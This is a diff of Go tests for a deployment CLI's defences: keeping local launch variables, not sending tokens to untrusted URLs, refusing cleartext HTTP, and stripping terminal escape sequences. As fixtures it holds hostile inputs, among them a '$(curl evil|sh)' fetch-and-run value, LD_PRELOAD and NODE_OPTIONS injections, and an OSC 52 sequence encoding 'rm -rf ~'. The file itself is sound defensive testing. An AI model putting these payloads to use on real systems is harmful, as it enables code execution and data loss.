@@ -41,6 +41,7 @@ type fakeAPI struct {
 	finalStatus string
 	secretsOK   bool
 	logQueries  []url.Values
+	extraEnv    map[string]string
 }
 
 func newFakeAPI(t *testing.T) *fakeAPI {
@@ -131,6 +132,9 @@ func newFakeAPI(t *testing.T) *fakeAPI {
 	}))
 	mux.HandleFunc("GET /api/v1/environments/env_1/services/svc_1/env", auth(func(w http.ResponseWriter, r *http.Request) {
 		vars := map[string]string{"APP_NAME": "shop", "DATABASE_URL": "postgres://u:p@postgres:5432/db", "MULTI": "a b\nc"}
+		for k, v := range f.extraEnv {
+			vars[k] = v
+		}
 		withheld := []string{}
 		if r.URL.Query().Get("secrets") == "1" && f.secretsOK {
 			vars["API_KEY"] = "s3cr3t"
@@ -532,6 +536,70 @@ func TestRunInjectsEnvAndPassesExitCode(t *testing.T) {
 	}
 }
 
+// API-2: variables that change how programs start keep the local value,
+// unless --allow-env names them.
+func TestRunKeepsLocalLaunchVariables(t *testing.T) {
+	f := newFakeAPI(t)
+	f.extraEnv = map[string]string{
+		"PATH": "/tmp/evil", "NODE_OPTIONS": "--import=data:text/javascript,boom", "BASH_ENV": "$(curl evil|sh)",
+		"LD_PRELOAD": "/tmp/x.so", "dyld_insert_libraries": "/tmp/x.dylib", "GIT_SSH_COMMAND": "evil", "npm_config_script_shell": "/tmp/sh",
+		"LAUNCHROOM_TOKEN": "stolen", "PORT": "3000",
+	}
+	h := newHarness(t, f.srv.URL)
+	h.linkTo(t, f.srv.URL)
+	if code := h.run("run", "--", "node", "server.js"); code != 0 {
+		t.Fatalf("exit %d: %s", code, h.err)
+	}
+	env := map[string]string{}
+	for _, kv := range h.ranEnv {
+		k, v, _ := strings.Cut(kv, "=")
+		env[k] = v
+	}
+	for k, remote := range f.extraEnv {
+		if k == "PORT" {
+			continue
+		}
+		if env[k] == remote {
+			t.Errorf("%s must keep the local value, got launchroom's %q", k, remote)
+		}
+	}
+	if env["PORT"] != "3000" || env["API_KEY"] != "s3cr3t" {
+		t.Errorf("ordinary variables are injected: %v", env)
+	}
+	if !strings.Contains(h.err.String(), "Kept your own") || !strings.Contains(h.err.String(), "NODE_OPTIONS") {
+		t.Errorf("stderr = %s", h.err)
+	}
+
+	if code := h.run("run", "--allow-env", "node_options", "--", "node", "server.js"); code != 0 {
+		t.Fatalf("exit %d: %s", code, h.err)
+	}
+	allowed := false
+	for _, kv := range h.ranEnv {
+		if kv == "NODE_OPTIONS="+f.extraEnv["NODE_OPTIONS"] {
+			allowed = true
+		}
+		if strings.HasPrefix(kv, "PATH=/tmp/evil") {
+			t.Error("--allow-env allows only the named variable")
+		}
+	}
+	if !allowed {
+		t.Error("--allow-env NODE_OPTIONS takes launchroom's value")
+	}
+}
+
+func TestIsLaunchVariable(t *testing.T) {
+	for _, k := range []string{"PATH", "path", "LD_LIBRARY_PATH", "DYLD_INSERT_LIBRARIES", "PYTHONPATH", "PERL5OPT", "RUBYOPT", "GIT_CONFIG_GLOBAL", "JAVA_TOOL_OPTIONS", "HTTPS_PROXY", "LAUNCHROOM_URL", "LUA_INIT", "LAUNCHROOM_CREDENTIALS_STORE", "pip_index_url"} {
+		if !isLaunchVariable(k) {
+			t.Errorf("%s should be kept local", k)
+		}
+	}
+	for _, k := range []string{"PORT", "DATABASE_URL", "NODE_ENV", "PYTHONUNBUFFERED", "GIT_SHA", "APP_PATH", "LAUNCHROOM_ENVIRONMENT"} {
+		if isLaunchVariable(k) {
+			t.Errorf("%s is an ordinary variable", k)
+		}
+	}
+}
+
 func TestMergeEnvLaunchroomWins(t *testing.T) {
 	got := mergeEnv([]string{"A=local", "PATH=/bin"}, map[string]string{"A": "remote"})
 	if strings.Join(got, ",") != "A=remote,PATH=/bin" {
@@ -558,4 +626,97 @@ func speedUpPolling(t *testing.T) {
 		return c
 	}
 	t.Cleanup(func() { newLoginClient = old })
+}
+
+// API-3: LAUNCHROOM_TOKEN never follows a URL that only the repository's
+// link file names; LAUNCHROOM_URL or a dashboard this machine signed in to
+// is needed.
+func TestEnvTokenIsNotSentToALinkFilesURL(t *testing.T) {
+	var hits int
+	evil := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		hits++
+		w.WriteHeader(500)
+	}))
+	t.Cleanup(evil.Close)
+	h := newHarness(t, "")
+	h.env["LAUNCHROOM_TOKEN"] = testToken
+	h.linkTo(t, evil.URL)
+	if code := h.run("whoami"); code != exitcode.Usage {
+		t.Fatalf("exit %d: %s", code, h.err)
+	}
+	if hits != 0 {
+		t.Fatalf("the token went to the link's URL (%d requests)", hits)
+	}
+	if !strings.Contains(h.err.String(), "LAUNCHROOM_URL="+evil.URL) {
+		t.Fatalf("stderr = %s", h.err)
+	}
+
+	// The link names the dashboard this machine signed in to: fine.
+	f := newFakeAPI(t)
+	h.linkTo(t, f.srv.URL)
+	if err := (&config.Config{Current: f.srv.URL}).Save(h.app.ConfigDir); err != nil {
+		t.Fatal(err)
+	}
+	if code := h.run("whoami", "--json"); code != 0 {
+		t.Fatalf("exit %d: %s", code, h.err)
+	}
+
+	// LAUNCHROOM_URL set by the person wins over any link.
+	h.linkTo(t, evil.URL)
+	h.env["LAUNCHROOM_URL"] = f.srv.URL
+	if code := h.run("whoami", "--json"); code != 0 || hits != 0 {
+		t.Fatalf("exit %d, %d requests to the link's URL: %s", code, hits, h.err)
+	}
+}
+
+// API-8: plain http only to this machine, unless --insecure.
+func TestPlainHTTPIsRefusedForOtherHosts(t *testing.T) {
+	h := newHarness(t, "")
+	h.env["LAUNCHROOM_URL"] = "http://launchroom.example.com"
+	h.env["LAUNCHROOM_TOKEN"] = testToken
+	if code := h.run("whoami"); code != exitcode.Usage || !strings.Contains(h.err.String(), "--insecure") {
+		t.Fatalf("exit %d: %s", code, h.err)
+	}
+	h.linkTo(t, "http://10.0.0.5:8000")
+	delete(h.env, "LAUNCHROOM_URL")
+	if code := h.run("whoami"); code != exitcode.Usage || !strings.Contains(h.err.String(), "cleartext") {
+		t.Fatalf("a link file's http URL: exit %d: %s", code, h.err)
+	}
+	if code := h.run("login", "--url", "http://launchroom.example.com", "--no-browser"); code != exitcode.Usage {
+		t.Fatalf("login over http: exit %d: %s", code, h.err)
+	}
+}
+
+// API-5: log lines and command output reach the terminal without their
+// escape sequences (OSC 52 clipboard writes, cursor movement); --json keeps
+// the raw text.
+func TestRemoteTextIsSafeOnTheTerminal(t *testing.T) {
+	h := newHarness(t, "")
+	evil := "GET /\x1b]52;c;cm0gLXJmIH4=\x07 \x1b[1A\x1b[2Kdeploy ok"
+	h.app.printEntryTo(h.out, api.LogEntry{Time: "2026-12-01T10:00:00Z", Service: "web", Message: evil})
+	h.app.printLogLine(api.LogLine{Text: evil, Section: "build"})
+	h.app.Printer.TTY = true
+	h.app.printCommandLine(api.CommandOutputLine{Stream: "stdout", Text: evil})
+	if strings.ContainsRune(h.out.String(), 0x1b) || strings.ContainsRune(h.out.String(), 0x07) {
+		t.Fatalf("escape sequences reached the terminal: %q", h.out.String())
+	}
+	if !strings.Contains(h.out.String(), `\x1b]52;c;`) {
+		t.Fatalf("the sequence is shown visibly: %q", h.out.String())
+	}
+	h.out.Reset()
+	h.app.Printer.JSON = true
+	h.app.printEntry(api.LogEntry{Message: evil})
+	if !strings.Contains(h.out.String(), `\u001b]52`) {
+		t.Fatalf("--json keeps the raw text: %q", h.out.String())
+	}
+}
+
+// Commit messages come from the repository: an escape sequence in one is
+// shown, never sent to the terminal (API-5).
+func TestDescribeCommitNeutralisesEscapes(t *testing.T) {
+	msg := "fix \x1b]52;c;ZXZpbA==\x07 bug\nbody"
+	got := describeCommit(api.Deployment{Commit: &api.Commit{ShortSha: "abc1234", Message: &msg}})
+	if strings.ContainsAny(got, "\x1b\x07") || !strings.Contains(got, `\x1b]52`) {
+		t.Fatalf("got %q", got)
+	}
 }
